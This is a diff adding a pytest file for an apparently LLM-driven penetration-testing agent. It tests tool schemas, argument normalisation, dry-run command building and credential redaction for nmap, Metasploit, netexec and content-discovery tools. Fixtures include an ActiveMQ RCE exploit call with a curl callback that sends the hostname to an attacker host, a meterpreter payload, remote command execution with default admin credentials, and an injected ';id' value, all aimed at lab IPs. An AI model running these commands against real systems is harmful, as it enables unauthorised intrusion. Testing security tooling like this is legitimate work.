@@ -1,0 +1,1913 @@
+from pathlib import Path
+from typing import Any
+import json
+import os
+import pytest
+import subprocess
+import sys
+
+from agent.core.executor import ToolExecutor
+from agent.core.models import Decision, PolicyDecision, ToolCall
+from agent.core.tool_arguments import normalize_tool_arguments
+from agent.core import tool_discovery
+from agent.core.tool_registry import ToolRegistry
+from agent.storage.evidence import EvidenceStore
+from agent.storage.session import SessionStore
+
+
+def test_evidence_store_tool_artifacts_are_unique_and_indexed(tmp_path: Path) -> None:
+    store = EvidenceStore(tmp_path / "runs", run_id="run")
+
+    first = store.write_tool_artifact("nmap_service_scan", "stdout", "first")
+    second = store.write_tool_artifact("nmap_service_scan", "stdout", "second")
+
+    assert first != second
+    assert first.read_text(encoding="utf-8") == "first"
+    assert second.read_text(encoding="utf-8") == "second"
+    index = [
+        json.loads(line)
+        for line in store.artifact_index_path.read_text(encoding="utf-8").splitlines()
+        if line.strip()
+    ]
+    assert [item["sequence"] for item in index] == [1, 2]
+    assert index[0]["path"] == str(first)
+    assert index[1]["path"] == str(second)
+
+
+def test_tool_registry_loads_and_exports_deepseek_schema() -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+
+    tool = registry.get("nmap_service_scan")
+    schemas = registry.to_deepseek_tools(phase="service_enumeration")
+
+    assert tool.binary == "nmap"
+    assert any(item["function"]["name"] == "nmap_service_scan" for item in schemas)
+
+
+def test_metasploit_argument_normalizer_drops_bad_rhost_and_bind_lhost() -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    tool = registry.get("metasploit_exploit")
+
+    args = normalize_tool_arguments(
+        tool,
+        {
+            "module": "exploit/multi/misc/example",
+            "target": "192.168.78.130",
+            "rport": 61616,
+            "payload": "cmd/windows/http/x64/meterpreter/bind_tcp",
+            "lhost": "0.0.0.0",
+            "lport": "5555",
+            "extra_options": {"RHOST": "0.0.0.0", "LHOST": "0.0.0.0", "LPORT": "5555"},
+        },
+    )
+
+    assert args["target"] == "192.168.78.130"
+    assert "lhost" not in args
+    assert "RHOST" not in args["extra_options"]
+    assert "LHOST" not in args["extra_options"]
+    assert args["extra_options"]["LPORT"] == "5555"
+
+
+def test_metasploit_exploit_normalizer_maps_top_level_cmd_to_extra_options() -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    tool = registry.get("metasploit_exploit")
+
+    args = normalize_tool_arguments(
+        tool,
+        {
+            "module": "exploit/multi/misc/apache_activemq_rce_cve_2023_46604",
+            "target": "192.168.78.130",
+            "rport": 61616,
+            "payload": "cmd/windows/generic",
+            "cmd": r"cmd.exe /c curl.exe http://192.168.78.129:8000/l4-%COMPUTERNAME%",
+            "srvhost": "192.168.78.129",
+            "srvport": 9001,
+            "lhost": "192.168.78.129",
+            "lport": 4444,
+        },
+    )
+
+    assert args["extra_options"]["CMD"].startswith("cmd.exe /c curl.exe")
+    assert args["extra_options"]["SRVHOST"] == "192.168.78.129"
+    assert args["extra_options"]["SRVPORT"] == 9001
+    assert "LHOST" not in args["extra_options"]
+    assert "LPORT" not in args["extra_options"]
+
+
+def test_target_shell_command_infers_target_from_command() -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    tool = registry.get("target_shell_command")
+
+    args = normalize_tool_arguments(
+        tool,
+        {
+            "command": "netexec winrm 192.168.78.130 -u admin -p pass -x whoami",
+        },
+    )
+
+    assert args["target"] == "192.168.78.130"
+
+
+def test_tool_registry_backfills_critical_builtin_tools_from_old_registry() -> None:
+    registry = ToolRegistry.from_serialized(
+        [
+            {
+                "id": "nmap_service_scan",
+                "binary": "nmap",
+                "category": "service_enumeration",
+                "phases": ["service_enumeration"],
+                "risk_level": "medium",
+                "timeout_seconds": 120,
+                "input_schema": {"target": "ip"},
+            }
+        ]
+    )
+
+    assert registry.has("kali_bash_exec")
+    assert registry.has("kali_bash_status")
+    assert registry.has("kali_bash_kill")
+    assert registry.has("python_probe_runner")
+    assert "rce_confirmation" in registry.get("python_probe_runner").phases
+    assert registry.has("activemq_openwire_command_probe")
+    assert "impact_validation" in registry.get("activemq_openwire_command_probe").phases
+    assert registry.get("activemq_openwire_command_probe").visible_to_llm is False
+    assert "activemq_openwire_command_probe" not in {tool.id for tool in registry.list(include_hidden=False)}
+
+
+def test_tool_registry_marks_required_function_arguments() -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    schemas = {
+        item["function"]["name"]: item["function"]["parameters"]
+        for item in registry.to_deepseek_tools()
+    }
+
+    assert "query" in schemas["metasploit_module_search"]["required"]
+    assert "target" in schemas["smbclient_enum"]["required"]
+    assert "module" in schemas["metasploit_check"]["required"]
+    assert "target" in schemas["metasploit_check"]["required"]
+    assert "target" in schemas["nmap_scan"]["required"]
+    assert "command" in schemas["local_shell_command"]["required"]
+    assert schemas["local_shell_command"]["properties"]["command"]["type"] == "string"
+    assert schemas["metasploit_module_run"]["properties"]["options"]["type"] == "object"
+
+
+def test_tool_registry_schema_marks_repairable_adapter_fields_optional() -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    schemas = {
+        item["function"]["name"]: item["function"]["parameters"]
+        for item in registry.to_deepseek_tools()
+    }
+
+    assert "url" not in schemas["gobuster_content_discovery"]["required"]
+    assert "wordlist" not in schemas["gobuster_content_discovery"]["required"]
+    assert "url" not in schemas["feroxbuster_content_discovery"]["required"]
+    assert "url_template" not in schemas["ffuf_content_discovery"]["required"]
+    assert "urls_or_hosts" not in schemas["httpx_probe"]["required"]
+    assert "scan_profile" not in schemas["nmap_scan"]["required"]
+
+
+def test_executor_dry_run_does_not_execute(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    tool = registry.get("nmap_service_scan")
+    call = ToolCall(tool_id=tool.id, arguments={"target": "192.168.78.130", "ports": ["80"]})
+    decision = PolicyDecision(Decision.ALLOW, ("test",), call)
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=True)
+
+    output = executor.execute(tool, decision)
+
+    assert output.status == "dry_run"
+    assert output.command[:2] == ("nmap", "-p")
+    assert "-oX" in output.command
+    assert store.timeline_path.exists()
+
+
+def test_nmap_service_scan_defaults_to_full_tcp_ports(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    tool = registry.get("nmap_service_scan")
+    call = ToolCall(tool_id=tool.id, arguments={"target": "192.168.78.130"})
+    decision = PolicyDecision(Decision.ALLOW, ("test",), call)
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=True)
+
+    output = executor.execute(tool, decision)
+
+    assert output.status == "dry_run"
+    ports = output.command[output.command.index("-p") + 1]
+    assert ports == "-"
+    assert "--open" in output.command
+
+
+def test_nmap_service_scan_respects_model_selected_ports(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    tool = registry.get("nmap_service_scan")
+    call = ToolCall(tool_id=tool.id, arguments={"target": "192.168.78.130", "ports": ["80", "445"]})
+    decision = PolicyDecision(Decision.ALLOW, ("test",), call)
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=True)
+
+    output = executor.execute(tool, decision)
+
+    assert output.status == "dry_run"
+    assert output.command[output.command.index("-p") + 1] == "80,445"
+    assert "--open" not in output.command
+
+
+def test_executor_builds_new_safe_adapters(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=True)
+
+    cases = [
+        ("httpx_probe", {"urls_or_hosts": ["192.168.78.130:80"], "probes": "-title"}),
+        ("enum4linux_ng", {"target": "192.168.78.130", "auth_mode": "anonymous"}),
+        ("nuclei_fingerprint", {"target": "http://192.168.78.130:8161/", "severity_allowlist": ["info", "low"]}),
+        ("nuclei_safe_templates", {"target": "http://192.168.78.130:8161/", "severity_allowlist": ["info", "low"]}),
+        ("metasploit_module_search", {"query": "activemq"}),
+        ("metasploit_module_info", {"module": "exploit/multi/http/apache_activemq_..." }),
+        ("metasploit_workspace_state", {}),
+        ("metasploit_module_options", {"module": "exploit/multi/http/apache_activemq_..."}),
+        ("metasploit_module_run", {"module": "auxiliary/scanner/http/title", "target": "192.168.78.130", "run_action": "check"}),
+        ("metasploit_session_list", {}),
+        ("metasploit_console_rpc", {"commands": ["use exploit/multi/misc/example", "set RHOSTS 192.168.78.130", "exploit -j"]}),
+    ]
+
+    for tool_id, arguments in cases:
+        tool = registry.get(tool_id)
+        call = ToolCall(tool_id=tool.id, arguments=arguments)
+        decision = PolicyDecision(Decision.ALLOW, ("test",), call)
+        output = executor.execute(tool, decision)
+        assert output.status == "dry_run"
+        assert output.command
+
+
+def test_command_template_tools_are_executable_and_redact_secrets(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=True, registry=registry)
+
+    ferox = registry.get("feroxbuster_content_discovery")
+    ferox_output = executor.execute(
+        ferox,
+        PolicyDecision(
+            Decision.ALLOW,
+            ("test",),
+            ToolCall(
+                ferox.id,
+                {
+                    "url": "http://192.168.78.130/",
+                    "wordlist": "/usr/share/wordlists/dirb/common.txt",
+                    "depth": 1,
+                },
+            ),
+        ),
+    )
+    rdp = registry.get("xfreerdp_connect_check")
+    rdp_output = executor.execute(
+        rdp,
+        PolicyDecision(
+            Decision.ALLOW,
+            ("test",),
+            ToolCall(rdp.id, {"target": "192.168.78.130", "username": "Administrator", "password_ref": "SuperSecret!"}),
+        ),
+    )
+
+    assert ferox_output.status == "dry_run"
+    assert ferox_output.command[:5] == (
+        "feroxbuster",
+        "-u",
+        "http://192.168.78.130/",
+        "-w",
+        "/usr/share/wordlists/dirb/common.txt",
+    )
+    assert "--silent" in ferox_output.command
+    assert "--json" in ferox_output.command
+    assert "--depth" in ferox_output.command
+    assert rdp_output.status == "dry_run"
+    assert "SuperSecret!" not in rdp_output.command
+    assert any("<redacted>" in item for item in rdp_output.command)
+
+
+def test_credential_candidate_query_returns_bounded_public_refs(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=False, registry=registry)
+    tool = registry.get("credential_candidate_query")
+
+    output = executor.execute(
+        tool,
+        PolicyDecision(
+            Decision.ALLOW,
+            ("test",),
+            ToolCall(tool.id, {"target": "192.168.78.130", "service": "smb", "include_defaults": True}),
+        ),
+    )
+
+    assert output.status == "success"
+    assert output.parsed_findings[0]["type"] == "credential_candidate_result"
+    assert output.parsed_findings[0]["candidate_count"] >= 1
+    assert "secret_material" not in output.parsed_findings[0]
+    assert "password" not in output.parsed_findings[0]["candidates"][0]
+    assert "windows_admin_admin" in output.stdout
+
+
+def test_curl_http_probe_accepts_http_candidate_and_redacts(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=True, registry=registry)
+    tool = registry.get("curl_http_probe")
+
+    output = executor.execute(
+        tool,
+        PolicyDecision(
+            Decision.ALLOW,
+            ("test",),
+            ToolCall(
+                tool.id,
+                {
+                    "url": "http://192.168.78.130:8161/",
+                    "credential_id": "http_admin_admin",
+                    "service": "http",
+                },
+            ),
+        ),
+    )
+
+    assert output.status == "dry_run"
+    assert "--user" in output.command
+    assert "admin:admin" not in output.command
+    assert "admin:<redacted>" in output.command
+    assert output.request_arguments["credential_id"] == "http_admin_admin"
+    assert "password_ref" not in output.request_arguments
+
+
+def test_curl_http_probe_attaches_request_host_to_proof_findings(tmp_path: Path, monkeypatch) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=False, registry=registry)
+    tool = registry.get("curl_http_probe")
+    call = ToolCall(tool_id=tool.id, arguments={"url": "http://192.168.78.130/proof.txt"})
+    decision = PolicyDecision(Decision.ALLOW, ("test",), call)
+
+    def fake_run(*_args: Any, **_kwargs: Any) -> Any:
+        class Result:
+            returncode = 0
+            stdout = "HTTP/1.1 200 OK\r\nContent-Length: 11\r\n\r\nPWNED proof\n"
+            stderr = ""
+
+        return Result()
+
+    monkeypatch.setattr("agent.core.executor.shutil.which", lambda _binary: "/usr/bin/curl")
+    monkeypatch.setattr("agent.core.executor.subprocess.run", fake_run)
+
+    output = executor.execute(tool, decision)
+    proof = next(item for item in output.parsed_findings if item.get("type") == "target_command_result")
+
+    assert output.status == "success"
+    assert proof["host"] == "192.168.78.130"
+    assert proof["url"] == "http://192.168.78.130/proof.txt"
+
+
+def test_windows_credential_tools_accept_candidate_ids_and_redact(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=True, registry=registry)
+
+    netexec = registry.get("netexec_protocol_enum")
+    netexec_output = executor.execute(
+        netexec,
+        PolicyDecision(
+            Decision.ALLOW,
+            ("test",),
+            ToolCall(
+                netexec.id,
+                {
+                    "target": "192.168.78.130",
+                    "protocol": "smb",
+                    "credential_id": "windows_admin_admin",
+                    "enumerate": "--shares",
+                },
+            ),
+        ),
+    )
+    rdp = registry.get("xfreerdp_connect_check")
+    rdp_output = executor.execute(
+        rdp,
+        PolicyDecision(
+            Decision.ALLOW,
+            ("test",),
+            ToolCall(rdp.id, {"target": "192.168.78.130", "credential_id": "windows_administrator_admin"}),
+        ),
+    )
+
+    assert netexec_output.status == "dry_run"
+    assert netexec_output.command[:4] == ("netexec", "smb", "192.168.78.130", "-u")
+    assert "<redacted>" in netexec_output.command
+    assert "admin" not in netexec_output.command[netexec_output.command.index("-p") + 1]
+    assert rdp_output.status == "dry_run"
+    assert "/u:Administrator" in rdp_output.command
+    assert any(item == "/p:<redacted>" for item in rdp_output.command)
+
+
+def test_netexec_winrm_one_shot_command_is_constructed_and_redacted(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=True, registry=registry)
+    tool = registry.get("netexec_protocol_enum")
+
+    output = executor.execute(
+        tool,
+        PolicyDecision(
+            Decision.ALLOW,
+            ("test",),
+            ToolCall(
+                tool.id,
+                {
+                    "target": "192.168.78.130",
+                    "protocol": "winrm",
+                    "credential_id": "windows_administrator_admin",
+                    "command": "whoami && hostname",
+                },
+            ),
+        ),
+    )
+
+    assert output.status == "dry_run"
+    assert output.command[:3] == ("netexec", "winrm", "192.168.78.130")
+    assert "-x" in output.command
+    rendered_command = output.command[output.command.index("-x") + 1]
+    assert "whoami" in rendered_command
+    assert "hostname" in rendered_command
+    assert "<redacted>" in output.command
+
+
+def test_evil_winrm_command_uses_noninteractive_netexec_and_redacts(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=True, registry=registry)
+    tool = registry.get("evil_winrm_connect_check")
+
+    output = executor.execute(
+        tool,
+        PolicyDecision(
+            Decision.ALLOW,
+            ("test",),
+            ToolCall(
+                tool.id,
+                {
+                    "target": "192.168.78.130",
+                    "credential_id": "windows_administrator_admin",
+                    "command": "whoami",
+                },
+            ),
+        ),
+    )
+
+    assert output.status == "dry_run"
+    assert output.command[:3] == ("netexec", "winrm", "192.168.78.130")
+    assert "-x" in output.command
+    assert output.command[output.command.index("-x") + 1] == "whoami"
+    assert "<redacted>" in output.command
+
+
+def test_content_discovery_defaults_reduce_model_argument_failures(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=True, registry=registry)
+
+    gobuster = registry.get("gobuster_content_discovery")
+    gobuster_output = executor.execute(
+        gobuster,
+        PolicyDecision(
+            Decision.ALLOW,
+            ("test",),
+            ToolCall(gobuster.id, {"target": "http://192.168.78.130/"}),
+        ),
+    )
+    ferox = registry.get("feroxbuster_content_discovery")
+    ferox_output = executor.execute(
+        ferox,
+        PolicyDecision(
+            Decision.ALLOW,
+            ("test",),
+            ToolCall(ferox.id, {"url": "http://192.168.78.130/"}),
+        ),
+    )
+
+    assert gobuster_output.status == "dry_run"
+    assert "-u" in gobuster_output.command
+    assert "http://192.168.78.130/" in gobuster_output.command
+    assert "/usr/share/wordlists/dirb/common.txt" in gobuster_output.command
+    assert ferox_output.status == "dry_run"
+    assert "--silent" in ferox_output.command
+    assert "/usr/share/wordlists/dirb/common.txt" in ferox_output.command
+
+
+def test_adapter_argument_normalization_handles_common_llm_variants(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=True, registry=registry)
+
+    cases = [
+        (
+            "gobuster_content_discovery",
+            {"base_url": "http://192.168.78.130/"},
+            ("gobuster", "dir", "-u", "http://192.168.78.130/"),
+        ),
+        (
+            "feroxbuster_content_discovery",
+            {"target": "http://192.168.78.130/"},
+            ("feroxbuster", "-u", "http://192.168.78.130/"),
+        ),
+        (
+            "ffuf_content_discovery",
+            {"url": "http://192.168.78.130/admin"},
+            ("ffuf", "-u", "http://192.168.78.130/admin/FUZZ"),
+        ),
+        (
+            "httpx_probe",
+            {"url": "http://192.168.78.130:8161", "probes": ["-title", "-tech-detect"]},
+            ("pd-httpx", "-silent", "-json", "-no-color", "-title", "-tech-detect"),
+        ),
+        (
+            "nuclei_fingerprint",
+            {"url": "http://192.168.78.130:8161", "severity_allowlist": "info,low"},
+            ("nuclei", "-target", "http://192.168.78.130:8161"),
+        ),
+    ]
+
+    for tool_id, arguments, expected_prefix in cases:
+        tool = registry.get(tool_id)
+        output = executor.execute(tool, PolicyDecision(Decision.ALLOW, ("test",), ToolCall(tool.id, arguments)))
+        assert output.status == "dry_run", output.stderr
+        assert output.command[: len(expected_prefix)] == expected_prefix
+        if tool_id in {"gobuster_content_discovery", "feroxbuster_content_discovery", "ffuf_content_discovery"}:
+            assert "/usr/share/wordlists/dirb/common.txt" in output.command
+
+
+def test_command_template_blocks_unsafe_paths_and_values(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=True, registry=registry)
+    tool = registry.get("feroxbuster_content_discovery")
+
+    outside = executor.execute(
+        tool,
+        PolicyDecision(
+            Decision.ALLOW,
+            ("test",),
+            ToolCall(tool.id, {"url": "http://192.168.78.130/", "wordlist": "C:/Windows/System32/drivers/etc/hosts"}),
+        ),
+    )
+    unsafe_value = executor.execute(
+        tool,
+        PolicyDecision(
+            Decision.ALLOW,
+            ("test",),
+            ToolCall(tool.id, {"url": "http://192.168.78.130/;id", "wordlist": "/usr/share/wordlists/dirb/common.txt"}),
+        ),
+    )
+
+    assert outside.status == "invalid_arguments"
+    assert "outside approved roots" in outside.stderr
+    assert unsafe_value.status == "invalid_arguments"
+    assert "Unsafe template value" in unsafe_value.stderr
+
+
+def test_tool_inventory_and_runtime_registration_tools(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=False, registry=registry)
+
+    inventory_tool = registry.get("tool_inventory_query")
+    inventory_output = executor.execute(
+        inventory_tool,
+        PolicyDecision(Decision.ALLOW, ("test",), ToolCall(inventory_tool.id, {"include_templates": True})),
+    )
+    proposal_tool = registry.get("tool_registration_propose")
+    proposal_output = executor.execute(
+        proposal_tool,
+        PolicyDecision(Decision.ALLOW, ("test",), ToolCall(proposal_tool.id, {"binary": "feroxbuster"})),
+    )
+
+    assert inventory_output.status == "success"
+    assert inventory_output.parsed_findings[0]["type"] == "tool_inventory_result"
+    assert "registration_templates" in inventory_output.stdout
+    assert proposal_output.status == "success"
+    assert proposal_output.parsed_findings[0]["type"] == "tool_registration_proposal"
+    assert proposal_output.parsed_findings[0]["tool_id"] == "feroxbuster_content_discovery"
+
+
+def test_tool_inventory_exposes_jndi_helper_capabilities(monkeypatch: pytest.MonkeyPatch) -> None:
+    def fake_which(binary: str) -> str | None:
+        if binary in {"java", "javac", "mvn"}:
+            return f"/usr/bin/{binary}"
+        return None
+
+    def fake_glob(pattern: str, *, max_matches: int = 8) -> list[Path]:
+        if "marshalsec" in pattern:
+            return [Path("/tmp/marshalsec/target/marshalsec-test-all.jar")]
+        return []
+
+    monkeypatch.setattr(tool_discovery.shutil, "which", fake_which)
+    monkeypatch.setattr(tool_discovery, "_glob_existing_paths", fake_glob)
+
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    inventory = tool_discovery.discover_known_tools(registry)
+    compact = tool_discovery.compact_tool_inventory(registry)
+
+    rows = {row["binary"]: row for row in inventory["tools"]}
+    assert rows["marshalsec"]["available"] is True
+    assert rows["marshalsec"]["path"].endswith("marshalsec-test-all.jar")
+    helpers = compact["available_specialized_helpers"]
+    assert any(item["binary"] == "marshalsec" and item["category"] == "jndi_rce_helper" for item in helpers)
+    assert any(item["binary"] == "java" and item["category"] == "runtime_or_build" for item in helpers)
+
+
+def test_nmap_scan_builds_capability_profiles(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=True)
+    tool = registry.get("nmap_scan")
+
+    host_discovery = executor.execute(
+        tool,
+        PolicyDecision(Decision.ALLOW, ("test",), ToolCall(tool.id, {"scan_profile": "host_discovery", "target": "192.168.78.130"})),
+    )
+    timed_host_discovery = executor.execute(
+        tool,
+        PolicyDecision(
+            Decision.ALLOW,
+            ("test",),
+            ToolCall(tool.id, {"scan_profile": "host_discovery", "target": "192.168.78.130", "timing": "T3"}),
+        ),
+    )
+    slow_host_discovery = executor.execute(
+        tool,
+        PolicyDecision(
+            Decision.ALLOW,
+            ("test",),
+            ToolCall(
+                tool.id,
+                {
+                    "scan_profile": "host_discovery",
+                    "target": "192.168.78.130",
+                    "timing": "T3",
+                    "max_retries": 2,
+                    "host_timeout": "45s",
+                },
+            ),
+        ),
+    )
+    targeted = executor.execute(
+        tool,
+        PolicyDecision(
+            Decision.ALLOW,
+            ("test",),
+            ToolCall(
+                tool.id,
+                {
+                    "scan_profile": "targeted_scripts",
+                    "target": "192.168.78.130",
+                    "ports": ["61616"],
+                    "scripts": ["banner"],
+                    "timing": "T3",
+                },
+            ),
+        ),
+    )
+
+    assert host_discovery.command == (
+        "nmap",
+        "-n",
+        "-sn",
+        "-T4",
+        "--max-retries",
+        "1",
+        "--host-timeout",
+        "15s",
+        "192.168.78.130",
+    )
+    assert timed_host_discovery.command == (
+        "nmap",
+        "-n",
+        "-sn",
+        "-T3",
+        "--max-retries",
+        "1",
+        "--host-timeout",
+        "15s",
+        "192.168.78.130",
+    )
+    assert slow_host_discovery.command == (
+        "nmap",
+        "-n",
+        "-sn",
+        "-T3",
+        "--max-retries",
+        "2",
+        "--host-timeout",
+        "45s",
+        "192.168.78.130",
+    )
+    assert "--script" in targeted.command
+    assert "banner" in targeted.command
+    assert "-T3" in targeted.command
+
+
+def test_nmap_host_discovery_timeout_keeps_partial_text_findings(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=False, registry=registry)
+    tool = registry.get("nmap_host_discovery")
+
+    def fake_run(*args: Any, **kwargs: Any) -> Any:
+        exc = subprocess.TimeoutExpired(cmd=args[0], timeout=kwargs.get("timeout"))
+        exc.stdout = (
+            b"Starting Nmap 7.98\n"
+            b"Nmap scan report for 10.134.87.142\n"
+            b"Host is up (0.00041s latency).\n"
+        )
+        exc.stderr = b""
+        raise exc
+
+    monkeypatch.setattr("agent.core.executor.shutil.which", lambda _binary: "/usr/bin/nmap")
+    monkeypatch.setattr("agent.core.executor.subprocess.run", fake_run)
+
+    output = executor.execute(
+        tool,
+        PolicyDecision(Decision.ALLOW, ("test",), ToolCall(tool.id, {"target": "10.134.87.0/24"})),
+    )
+
+    assert output.status == "timeout"
+    assert "Nmap scan report for 10.134.87.142" in output.stdout
+    assert any(
+        item.get("type") == "target_candidate" and item.get("host") == "10.134.87.142"
+        for item in output.parsed_findings
+    )
+
+
+def test_nmap_scan_extra_args_allow_deep_version_fingerprinting(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=True)
+    tool = registry.get("nmap_scan")
+
+    output = executor.execute(
+        tool,
+        PolicyDecision(
+            Decision.ALLOW,
+            ("test",),
+            ToolCall(
+                tool.id,
+                {
+                    "scan_profile": "service_version",
+                    "target": "192.168.78.130",
+                    "ports": ["8080"],
+                    "extra_args": ["--version-all", "--version-intensity 9", "-Pn", "-n"],
+                },
+            ),
+        ),
+    )
+
+    assert output.status == "dry_run"
+    assert "--version-all" in output.command
+    assert "--version-intensity" in output.command
+    assert "9" in output.command
+    assert "-Pn" in output.command
+    assert "-n" in output.command
+
+
+def test_nmap_scan_extra_args_are_passed_through_without_adapter_allowlist(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=True)
+    tool = registry.get("nmap_scan")
+
+    output = executor.execute(
+        tool,
+        PolicyDecision(
+            Decision.ALLOW,
+            ("test",),
+            ToolCall(
+                tool.id,
+                {
+                    "scan_profile": "service_version",
+                    "target": "192.168.78.130",
+                    "ports": ["8080"],
+                    "extra_args": ["--script vuln", "-oN out.txt"],
+                },
+            ),
+        ),
+    )
+
+    assert output.status == "dry_run"
+    assert "--script" in output.command
+    assert "vuln" in output.command
+    assert "-oN" in output.command
+    assert "out.txt" in output.command
+
+
+def test_nmap_scan_deprecated_extra_safe_args_alias_still_works(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=True)
+    tool = registry.get("nmap_scan")
+
+    output = executor.execute(
+        tool,
+        PolicyDecision(
+            Decision.ALLOW,
+            ("test",),
+            ToolCall(
+                tool.id,
+                {
+                    "scan_profile": "service_version",
+                    "target": "192.168.78.130",
+                    "ports": ["8080"],
+                    "extra_safe_args": ["--version-all"],
+                },
+            ),
+        ),
+    )
+
+    assert output.status == "dry_run"
+    assert "--version-all" in output.command
+
+
+def test_nmap_scan_accepts_common_model_aliases_and_safe_script_wildcard(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=True)
+    tool = registry.get("nmap_scan")
+
+    full = executor.execute(
+        tool,
+        PolicyDecision(Decision.ALLOW, ("test",), ToolCall(tool.id, {"scan_profile": "all_ports", "target": "192.168.78.130"})),
+    )
+    targeted = executor.execute(
+        tool,
+        PolicyDecision(
+            Decision.ALLOW,
+            ("test",),
+            ToolCall(
+                tool.id,
+                {
+                    "scan_profile": "vuln",
+                    "target": "192.168.78.130",
+                    "ports": ["445"],
+                    "scripts": ["smb-vuln*"],
+                },
+            ),
+        ),
+    )
+
+    assert full.status == "dry_run"
+    assert full.command[full.command.index("-p") + 1] == "-"
+    assert targeted.status == "dry_run"
+    scripts = targeted.command[targeted.command.index("--script") + 1]
+    assert "smb-vuln-ms17-010" in scripts
+
+
+def test_nmap_scan_defaults_to_full_tcp_when_profile_omitted(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=True)
+    tool = registry.get("nmap_scan")
+
+    output = executor.execute(
+        tool,
+        PolicyDecision(Decision.ALLOW, ("test",), ToolCall(tool.id, {"target": "192.168.78.130"})),
+    )
+
+    assert output.status == "dry_run"
+    assert output.request_arguments["scan_profile"] == "full_tcp"
+    assert output.command[output.command.index("-p") + 1] == "-"
+    assert "--open" in output.command
+    assert "-sV" in output.command
+
+
+def test_local_file_tools_execute_inside_project_roots(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=False)
+
+    read_tool = registry.get("local_file_read")
+    read_output = executor.execute(
+        read_tool,
+        PolicyDecision(Decision.ALLOW, ("test",), ToolCall(read_tool.id, {"path": "configs/tools.example.yaml", "max_chars": 80})),
+    )
+    list_tool = registry.get("local_file_list")
+    list_output = executor.execute(
+        list_tool,
+        PolicyDecision(Decision.ALLOW, ("test",), ToolCall(list_tool.id, {"path": "configs", "max_entries": 5})),
+    )
+    write_tool = registry.get("local_file_write_artifact")
+    write_output = executor.execute(
+        write_tool,
+        PolicyDecision(Decision.ALLOW, ("test",), ToolCall(write_tool.id, {"path": "notes/test.txt", "content": "hello"})),
+    )
+
+    assert read_output.status == "success"
+    assert "version" in read_output.stdout
+    assert list_output.status == "success"
+    assert list_output.parsed_findings[0]["type"] == "local_file_list"
+    assert write_output.status == "success"
+    assert "local_file_write" in write_output.stdout
+    assert '"serve_hints"' in write_output.stdout
+    assert '"preferred_server_cwd": "artifacts"' in write_output.stdout
+    assert '"if_serving_artifacts_dir_url_path": "/notes/test.txt"' in write_output.stdout
+
+
+def test_local_file_read_allows_configured_tool_source_roots(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
+    tool_root = tmp_path / "tool-source"
